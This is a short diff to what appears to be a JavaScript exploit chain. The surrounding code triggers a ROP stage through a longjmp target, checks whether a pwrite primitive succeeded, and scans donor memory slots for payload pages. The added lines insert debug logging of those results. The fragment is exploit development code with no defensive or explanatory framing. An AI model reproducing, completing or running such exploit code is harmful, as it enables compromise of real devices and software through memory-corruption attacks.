@@ -2530,6 +2530,7 @@ return;
     triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
     const p12vFillL = stage_view.getUint32(RESULT_OFF, true), p12vFillH = stage_view.getUint32(RESULT_OFF + 4, true);
     probePost('p12v-patfill', `res=0x${hex32(p12vFillH)}${hex32(p12vFillL)}`);
+    try { logger.info(`P12FD_DONOR_FILL|donor=1|res=0x${hex32(p12vFillH)}${hex32(p12vFillL)}`); } catch (ignore_direct_log) {}
     if (p12vFillL !== 0x200000 || p12vFillH !== 0) {
       verdict('P12V_PWRITE_FAIL|res=0x' + hex32(p12vFillH) + hex32(p12vFillL), 'fail');
       return;
@@ -2589,6 +2590,7 @@ return;
     triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
     const p12v2FillL = stage_view.getUint32(RESULT_OFF, true), p12v2FillH = stage_view.getUint32(RESULT_OFF + 4, true);
     probePost('p12v2-patfill', `res=0x${hex32(p12v2FillH)}${hex32(p12v2FillL)}`);
+    try { logger.info(`P12FD_DONOR_FILL|donor=2|res=0x${hex32(p12v2FillH)}${hex32(p12v2FillL)}`); } catch (ignore_direct_log) {}
     if (p12v2FillL !== 0x200000 || p12v2FillH !== 0) {
       verdict('P12V2_PWRITE_FAIL|res=0x' + hex32(p12v2FillH) + hex32(p12v2FillL), 'fail');
       return;
@@ -3498,6 +3500,7 @@ return;
     let p12fdMaxK = 6;
     let p12fdMaxFd = 0x83c;
     const p12fdPayCount = () => p12fdAll.reduce((n, s) => n + (s.pays > 0 ? 1 : 0), 0);
+    try { logger.info('P12FD_SCAN0|payPages=' + p12fdPayCount()); } catch (ignore_direct_log) {}
     if (p12fdPayCount() === 0) {
       // Coarse scan only reads the first 4 KB of each 16 KB donor slot.
       // When it finds nothing, scan the other three 4 KB sub-pages before
